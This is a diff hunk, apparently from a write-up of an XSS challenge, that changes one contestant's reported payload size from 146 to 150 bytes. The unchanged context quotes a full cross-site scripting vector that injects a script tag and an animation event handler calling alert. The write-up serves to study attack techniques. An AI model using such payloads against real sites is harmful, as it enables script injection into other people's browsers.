@@ -604,7 +604,7 @@ Masato's first vector worked on Edge. But it contained too much 0-day to show he
 ```html
 k/index2.php'o<script>nfocus=location=`index3/${all[60].src}%26xss='onanimationcut='alert(location)%26css=*{animation:a}@keyframes%2Ba{`+id=a+tabindex=0#a
 ```
-## Oren Hafif, 146 bytes, Chrome, no user interaction
+## Oren Hafif, 150 bytes, Chrome, no user interaction
 
 Oren submitted the shortest animation-based vector, highly optimized, abusing a CSS parser quirk to save a byte. Thsi should be as short as it gets with animations.
 
